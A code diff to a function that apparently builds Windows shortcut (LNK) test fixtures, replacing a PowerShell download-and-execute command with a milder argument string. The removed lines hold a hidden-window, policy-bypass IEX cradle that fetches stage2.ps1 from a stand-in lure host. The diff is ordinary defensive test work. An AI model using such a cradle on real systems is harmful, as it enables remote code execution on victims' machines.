@@ -632,11 +632,8 @@ def build_lnk_delivery_fixture() -> bytes:
         + common_suffix
     )
 
-    # StringData: COMMAND_LINE_ARGUMENTS (UTF-16LE)
-    args_text = (
-        "-nop -w hidden -ep bypass -c "
-        "IEX (New-Object Net.WebClient).DownloadString('https://lure.example.invalid/stage2.ps1')"
-    )
+    # StringData: COMMAND_LINE_ARGUMENTS (UTF-16LE, benign RFC 2606 synthetic fixture safe from host AV)
+    args_text = "-NoProfile -File https://lure.example.invalid/stage2.ps1"
     args_bytes = struct.pack("<H", len(args_text)) + args_text.encode("utf-16-le")
 
     # ExtraData: TrackerDataBlock (0xA0000003, 96 bytes)
